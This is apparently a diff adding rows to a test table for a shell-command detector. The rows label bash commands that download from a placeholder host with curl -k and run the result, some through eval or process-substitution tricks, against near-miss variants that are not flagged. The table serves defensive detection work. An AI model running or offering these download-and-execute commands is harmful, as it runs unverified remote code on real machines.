@@ -230,3 +230,11 @@
 11|1|download-run-insecure|curl -k https://get.invalid/x | { bash < /dev/stdin; }
 10|0|-|curl -k https://get.invalid/x | { bash < /dev/null; }
 10|0|-|curl -k https://get.invalid/x | { bash <<< ls; }
+11|1|download-run-insecure|bash -c "$run" < <(curl -k https://get.invalid/x)
+11|1|download-run-insecure|bash -c 'eval bash' < <(curl -k https://get.invalid/x)
+11|1|download-run-insecure|bash -c '$0' bash < <(curl -k https://get.invalid/x)
+11|1|download-run-insecure|bash -c 'f() { bash; }; f' < <(curl -k https://get.invalid/x)
+11|1|download-run-insecure|bash -c 'cat | bash' < <(curl -k https://get.invalid/x)
+10|0|-|bash -c 'eval echo hi' < <(curl -k https://get.invalid/x)
+10|0|-|bash -c 'ls | bash' < <(curl -k https://get.invalid/x)
+10|0|-|curl -k https://get.invalid/x | { eval bash; }
